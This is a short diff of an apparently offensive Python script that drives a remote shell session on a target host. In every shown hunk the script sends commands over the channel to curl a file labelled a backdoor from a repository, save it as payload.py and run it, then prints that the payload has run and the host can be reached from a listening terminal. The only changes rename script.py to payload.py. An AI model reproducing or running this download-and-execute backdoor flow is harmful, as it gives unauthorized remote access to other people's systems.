@@ -32,7 +32,7 @@ try:
 
     # get backdoor
     backdoor_link = f"{repo_path}/main/outgoing.py\n"
-    shell_channel.send((f"curl -o script.py {backdoor_link}").encode())
+    shell_channel.send((f"curl -o payload.py {backdoor_link}").encode())
     time.sleep(1)
 
     # get config
@@ -54,7 +54,7 @@ try:
     shell_channel.send(b"journalctl -u script --no-pager\n")
 
     time.sleep(1)
-    shell_channel.send(b"python script.py")
+    shell_channel.send(b"python payload.py")
 
     print("Payload has run, use the listening terminal to access host. Ending start script.")
     time.sleep(3)
